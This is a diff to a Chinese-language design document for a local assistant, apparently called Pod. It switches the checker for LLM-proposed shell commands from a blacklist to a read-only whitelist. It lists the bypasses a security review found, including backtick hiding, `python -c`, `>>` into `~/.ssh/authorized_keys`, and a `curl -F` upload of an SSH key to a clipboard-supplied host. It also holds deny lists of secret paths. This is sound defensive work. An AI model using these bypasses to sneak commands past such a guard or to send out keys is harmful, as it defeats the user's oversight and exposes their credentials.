@@ -644,20 +644,58 @@ user 訊息是句子、情境（同判斷，§3 的來源名稱，每個值截 2
 
 - 說的話（say、explain）一律經過 s2twp（`enrich.taiwan_text`，保留換行；「許可權」換回「權限」、「臺」換成「台」）；
   **指令本身不轉**：執行的字串要和顯示的完全相同
-- 指令要先過 `vet` 才會變成提案，依序：
+- 指令要先過 `vet`。**只有白名單上的唯讀用法會變成提案**（2026-10-20 改；之前是黑名單，見下面「為什麼是白名單」）。
+  Ready 要同時符合：
+
+  1. 是單純的 argv：沒有任何 shell 語法（`| & ; < > ( ) $` 反引號、`* ? [ ] { }`、`\ ! #`、換行、`VAR=` 開頭），
+     `~` 只能是開頭的 `~` 或 `~/`，由 Pod 自己展開成家目錄（提案顯示的就是展開後的路徑）
+  2. 程式名稱在 `fallback.READ_ONLY` 裡，而且用法符合它的 `Shape`：允許的子命令、允許的選項（不在表裡的選項一律不行）、
+     子命令後面能不能再接參數。包裝程式（env、nice、timeout、xargs、nohup…）都不在表裡
+  3. 整行沒有碰到私密資料：`~/.ssh`、`~/.gnupg`、`~/.password-store`、`~/.local/share/keyrings`、`.env`、`.netrc`、
+     `credential`／`token`／`secret`、`id_ed25519` 之類、`/etc/shadow`、`/etc/sudoers`；白名單上的程式也要過這一關
+
+  白名單（第一輪，每一項都是查狀態；寫入的用法不在 Shape 裡）：
+
+  | 程式 | 允許 | 刻意不收 |
+  |---|---|---|
+  | `df` `du` `lsblk` `uname` `uptime` `lsusb` `lspci` `ps` `ls` | 任何選項與參數（這些程式沒有寫入的選項） | |
+  | `whoami`、`which [-a]`、`hostnamectl [status]` | 只有這些形式 | `hostnamectl hostname X`（設定） |
+  | `free` | 單位、`-h`、`-w`、`-t`… | `-s`、`-c`（重複到逾時） |
+  | `date` | `-u`、`-I`、`-R`、`--rfc-3339`、`-d`，位置參數只能是 `+格式` | `-s`、`date MMDDhhmm`（設定時間） |
+  | `sensors` | `-A`、`-u`、`-j`、`-f`、晶片名稱 | `-s`（設定上下限）、`-c` |
+  | `upower` | `-e`、`-d`、`-i 路徑`、`-v`、`-w` | `--monitor`（不會結束） |
+  | `ss` | `-tulpnaxw46semiorH` 與對應的長選項、篩選條件 | `-K`（kill）、`-D`（寫檔）、`-F`、`-E`、`-N` |
+  | `ip` | `addr`／`link`／`route`／`neigh`（含 `a`、`l`、`r`）＋ 沒有動詞或 `show`／`list`／`ls`；`route get`；`-br -j -4 -6 -s -d -o -c` | `set`、`add`、`del`、`flush`；`-b`／`-batch`、`-force`、`-n`／`netns`。ip 的 `-br` 不拆成 `-b -r` |
+  | `nmcli` | 單獨、`general [status]`、`device [status｜show…]`、`device wifi [list…]`、`connection [show…]`、`radio [wifi｜wwan｜all]`（只看）；`-t -p -f -g -c -m -e --active --order --rescan` | `-s`／`--show-secrets`、`-a`、`radio wifi off`、`connection up`、`device wifi connect` |
+  | `systemctl` | 單獨、`status`、`is-active`／`is-enabled`／`is-failed`、`list-units`／`list-timers`／`list-unit-files`／`list-sockets`；`--user`、`--failed`、`-a`、`-l`、`--type`、`--state`、`-n`… | `start`／`stop`／`enable`／`disable`／`edit`…；`show`、`cat`（可能印出 Environment= 裡的密碼） |
+  | `journalctl` | `-u`、`--user`、`-b [-1]`、`-n`、`-e`、`-x`、`-r`、`-k`、`-p`、`--since`／`--until`、`-o`、`-g`、`-t`、`--no-pager`… | `-f`（不會結束）、`--vacuum-*`、`--rotate`、`--flush` |
+  | `pacman` | `-Q` 加任何查詢修飾、`-Ss`／`-Si`／`-Sl`／`-Sg`、`-F`（`-l`、`-x`） | `-S` 單獨（安裝）、`-y`、`-u`、`-R`、`-U`、`-D`、任何長選項 |
+  | `hyprctl` | `monitors [all]`、`clients`、`activewindow`、`activeworkspace`、`workspaces`、`devices`、`version`；`-j` | `dispatch`、`keyword`、`reload`、`--batch`、`-i` |
+  | `wpctl` | `status`、`inspect`、`get-volume` | `set-volume`、`set-default`… |
+  | `rfkill` | 單獨、`list`；`-n -J -r -o` | `block`、`unblock` |
+  | `nvidia-smi` | 單獨、`-q [-d X]`、`-L`、`--query-gpu=… --format=…`、`-i N`（會叫醒獨顯） | `-pm`、`-pl`、`-r` 之類的設定，`-l`（不會結束） |
+
+  一定要帶值的選項（`-u unit`）會吃掉下一個字；選擇性帶值的（journalctl `-n`、`-b`）不算，下一個字照樣檢查，
+  所以 `journalctl -n --vacuum-time=1s` 不會因為「被當成 -n 的值」而放過。
+
+  不是 Ready 的一律只顯示，**沒有「執行」選項**；舊的分類只用來決定顯示時的理由（依序，第一個符合的）：
 
   | 結果 | 條件 | Pod 的處理 |
   |---|---|---|
-  | Unparsable | shlex 解析失敗、空的、不只一行 | 警告，顯示指令，不執行 |
+  | Unparsable | 不只一行、shlex 解析失敗、空的 | 警告，顯示指令 |
   | Manual（root） | 任何地方出現 sudo／doas／pkexec／su／run0，paru／yay，系統層級的 `systemctl start/stop/…` | 同 recipe 的 sudo：警告並顯示完整指令，請使用者自己執行 |
-  | Manual（破壞性） | rm、dd、mkfs、shred、wipefs、fdisk 類、truncate、kill／pkill／killall、關機類；`chmod/chown -R`；`find -delete`／`-exec rm`；`git reset --hard`／`clean`／`push -f`；`crontab`（不是 `-l`）；`mv … /dev/null`；`>`、`tee`（沒有 `-a`）覆寫已存在的檔案；`curl|wget` 交給 sh／python 之類；fork bomb | 警告（說出理由）並顯示完整指令，不執行 |
-  | Missing | 某一段的程式不在 PATH | 說明要用到哪個程式、目前沒有，指令僅供參考（不宣稱是哪個套件） |
-  | Invented | 佔位符（`{mac_address}`、`username`、`/path/to`…），或句子與情境裡沒有的網址、IP（127.0.0.1、8.8.8.8 等除外）、父目錄也不存在的路徑 | 說明是模型自己填的值，不執行（同判斷的 slot 規則） |
-  | Interactive | htop、vim、less、watch、ssh、沒有參數的 top／bluetoothctl／python… | 說明要在終端機裡開；executor 沒有終端機 |
-  | Ready | 其餘 | 提案「執行 <指令>」＋ ▸ 執行 ▸ 解說 ▸ 取消，**一律要使用者選「執行」**；有 shell 語法（`| ; > $ ~ *`…）才用 `sh -c` |
+  | Manual（私密資料） | 上面第 3 點 | 警告「指令會碰到私密資料（.ssh）」並顯示完整指令 |
+  | Manual（破壞性） | rm、dd、mkfs、shred、wipefs、fdisk 類、truncate、kill 類、關機類；`chmod/chown -R`；`find -delete`／`-exec`；`git reset --hard`／`clean`／`push -f`；`crontab`（不是 `-l`）；`mv … /dev/null`；`curl|wget` 交給直譯器；fork bomb；`sh -c '…'`、`hyprctl dispatch exec …`、含空白的參數裡面的指令 | 警告（說出理由）並顯示完整指令 |
+  | Missing | 某一段的程式不在 PATH | 說明要用到哪個程式、目前沒有，指令僅供參考 |
+  | Invented | 佔位符，或句子與情境裡沒有的網址、IP、父目錄也不存在的路徑 | 說明是模型自己填的值 |
+  | Interactive | htop、vim、less、watch、ssh、沒有參數的 top／bluetoothctl／python… | 說明要在終端機裡開 |
+  | Shown | 其餘不在白名單的：`會寫入 X`（重新導向）、`用到 shell 語法`、`X 不在 Pod 會代為執行的唯讀指令清單上`、`這種 X 的用法不在唯讀清單上`、`沒辦法檢查指令裡的路徑`（檔名太長之類的 OSError） | 「這個指令 Pod 不會代為執行（理由），可以自己複製到終端機確認後再跑。指令：…」 |
+  | Ready | 上面三點都符合 | 提案「執行 <指令>」＋ ▸ 執行 ▸ 解說 ▸ 取消，**一律要使用者選「執行」**；以 argv 執行，不經 `sh -c` |
 
-  `sh -c '…'`、`hyprctl dispatch exec …` 與含空白的參數會再檢查一次裡面的指令（Manual 優先）
-- 執行的指令記進 `actions.jsonl`：recipe 記 `model-fallback`、trust 記 `draft`、risk 一律記 `write`（不知道它改了什麼）
+  句子與情境（含剪貼簿、選取）只用來判斷值是不是模型自己填的（Invented），**不會讓指令變成 Ready**：
+  能不能執行只看白名單。`vet` 不會丟例外：檢查路徑的 OSError 變成 Shown；brain 呼叫 vet 的地方也包起來，
+  vet 出錯時照樣回答（Shown）、照樣寫路由紀錄
+- 執行的指令記進 `actions.jsonl`：recipe 記 `model-fallback`、trust 記 `draft`、risk 記 `read`（只有白名單上的唯讀用法會執行）
 - 回覆：chat 直接用模型的段落；answer／propose 先加一段「報告：沒有現成的 recipe，以下是本地模型的回答，未經確認。」，
   重複指令的段落拿掉（指令由提案或警告顯示一次）；有 explain 時提供 ▸ 解說，內容前面標「（以下由本地模型撰寫，未經確認）」
 - 失敗（連不上、逾時 30 秒、輸出不合格）：照舊說沒有 recipe，加一句「本地模型目前沒有回應」；log 一行，60 秒內不再呼叫（同判斷）
@@ -687,7 +725,7 @@ Thinking 用 `reasoning_format: "deepseek"`：思考段落分到 `reasoning_cont
 - 都會用情境：r048 的 `terminal.last_output`（pacman 檔案衝突）兩個都解讀對；r011／r012 的選取檔案、r038 的剪貼簿網址都放進指令
 - Instruct 第三版 22 個可執行提案中，我判斷 13 個正確（df、nvidia-smi、ip addr、tar／unzip 選取的檔、`nmcli radio wifi off`、yt-dlp…）、
   2 個部分正確、7 個錯（例如 `du … | tail -5` 取到最小的、`hyprctl client list`、互動式的 htop；htop 之後加了 Interactive 擋下）。
-  錯的指令都只會失敗，沒有一個是破壞性的：破壞性的與 sudo 的都被 vet 擋成 Manual，佔位符與沒裝的程式也沒有變成提案
+  錯的指令都只會失敗，沒有一個是破壞性的：破壞性的與 sudo 的都被 vet 擋成 Manual，佔位符與沒裝的程式也沒有變成提案（這是當時黑名單的結果；之後換成白名單，22 個只剩 4 個能執行，見「為什麼是白名單」）
 - 第一版 Instruct 完全不提 propose，是因為提示說「你不能執行任何東西」，它就回答「無法確認」；第三版改說「你自己不能執行，但 propose 的指令會在使用者按執行後由 Pod 執行」
 - 第一版的 chat 範例（「今天好累」）被原樣抄去回「早安」「謝謝」「晚安」；改成三個不在測試裡的語氣示範後，「早安 Pod」→「早安。Pod 進入待命。」
 
@@ -703,6 +741,34 @@ daemon 實測（`pod-dev serve`，真的 private_data，2026-10-20；秒數是 q
 - 評估是我（Claude）逐句看的，不是使用者確認的標記；句子只有 55 句，其中 Thinking 第三版只跑了 18 句
 - 模型不知道這台電腦實際裝了什麼（只看得到提示裡的幾項），所以會提沒裝的工具（Missing 擋下）或錯的旗標（執行會失敗）
 - `/org/freedesktop/...` 這類 D-Bus 路徑會被當成不存在的檔案路徑擋下（Invented 的誤判）
+
+#### 為什麼是白名單（2026-10-20，`experiments/fallback/revet.py`）
+
+第一版的 vet 是黑名單：列出危險的程式與寫法，其餘都 Ready（有 shell 語法就用 `sh -c`）。獨立的安全檢視用真的 `vet`
+重現了一長串漏洞：反引號與 `if/for/{ … }` 藏指令、`find -exec shred`、`python3 -c`／`perl -e`／`awk system()`、
+`nice -n 10 rm`、`>>` 寫進 `~/.ssh/authorized_keys`／`~/.bashrc`／`hyprland.lua`（測試還把 `>>` 釘成 Ready）、
+`cp`／`mv`／`sed -i`／`ln -sf` 覆寫、`git config --global`、`systemctl --user disable --now`、`chmod 777 ~/.ssh`、
+`curl -F f=@~/.ssh/id_ed25519 <主機>`（主機放在剪貼簿就算「使用者給的」，繞過 Invented）、讀 `~/.ssh`／`.env` 不檢查，
+以及路徑元件超過 255 字時 `Path.exists` 丟 ENAMETOOLONG，整輪變成「brain failed」、沒有路由紀錄。
+每個洞都要再加一條規則，shell 能藏指令的地方補不完，所以換成白名單：能執行的是一張短表，表外的一律只顯示。
+這些漏洞都寫成了 `tests/test_fallback.py` 的測試（`REVIEW_BYPASSES` 等），舊的 vet 放過其中 21／37 句。
+
+用快取的 Instruct 第三版輸出重跑（不呼叫模型；35 個 propose）：Ready 從 21 個（第三版當時 22 個，之後 htop 改成 Interactive）
+變成 **4 個**：`nvidia-smi` ×2、`hyprctl monitors`、`ip addr show`。失去 Ready 的 17 個：
+
+| 句子 | 指令 | 判斷 |
+|---|---|---|
+| r011／r012／r013 | `tar -xzf`／`unzip`／`zip -r` 選取的檔案 | **真的損失**：指令正確，使用者要的就是這個；但它們會寫檔，不屬於唯讀 |
+| r039、r042 | `ffmpeg` 縮小影片、`magick` 縮圖 | **真的損失**：正確，但會寫出新檔 |
+| r038 | `yt-dlp` 剪貼簿的網址 | **真的損失**：正確，但會連網、寫檔 |
+| h6 | `nmcli radio wifi off` | **真的損失**：正確，但改變系統狀態 |
+| r033 | `ss -tuln \| grep ':8080'` | **真的損失**：正確；`ss -tuln` 單獨會 Ready，管線不行 |
+| r022、r026、r027 | `wpctl status \| grep`、`df -h \| grep`、`du -Sh / \| sort \| head` | 小損失：只部分正確，前半段單獨會 Ready |
+| r021 | `hyprctl dispatch hl.dsp.exec_cmd("wpctl set-volume …")` | 不算損失：意圖對，但是透過 dispatch 執行的寫入，正是要擋的寫法 |
+| r003、r017、r018、h3、r044 | ffmpeg 錯的參數、`kscreen-doctor`（KDE）、`hyprctl client list`、取到最小的 `du … \| tail`、開 GUI 的 `fcitx5-configtool` | 不算損失：指令本來就錯，或不該由 Pod 開 |
+
+8 個正確的提案變成只顯示：這是換來「model 寫的字永遠不會在使用者按一下之後寫檔、連網或改系統」的代價。
+這些寫入的作法該變成 curated recipe（有 slot、有 `risk`，`tar`／`unzip` 正是評估資料裡「解壓縮這個」要的），不是靠模型臨場提。
 
 ## 13. LLM 在建置階段的工作
 
@@ -827,7 +893,10 @@ LLM 不只在使用者發問時才出現；匯入和更新 recipe 時也會用�
   調權重量不出差別。門檻要等 recipe 增加到幾十份再量
 
 - NoMatch 的 fallback（2026-10-20）：4B Instruct 一次回答（chat／answer／propose），沒有工具；指令經過 vet，一律要確認，
-  root 與破壞性的只顯示；Thinking 量過，太慢（中位數 42 秒）且 15% 沒有答案，不採用（§12「NoMatch → fallback」）
+  只有白名單上的唯讀用法能執行（argv、不經 shell），其餘只顯示；Thinking 量過，太慢（中位數 42 秒）且 15% 沒有答案，不採用（§12「NoMatch → fallback」）
+- fallback 指令的檢查用白名單、不用黑名單（2026-10-20）：黑名單被安全檢視找出二十多種繞過（反引號、`find -exec`、
+  `python -c`、`>>` 寫進 `~/.ssh`、`curl -F` 外流……），每個洞都要再補一條規則、永遠補不完；白名單只放查狀態的用法，
+  句子與情境不能讓指令變成可執行。代價是 8 個正確但會寫入的提案變成只顯示（§12「為什麼是白名單」）
 - NoMatch 的救援（兩路互相佐證 → Clarify，2026-10-20）：量過、不採用，`Thresholds.rescue` 預設 `off`（旗標留著給之後重量）；數字與原因見 §12「救援實驗」
 
 ## 待決定
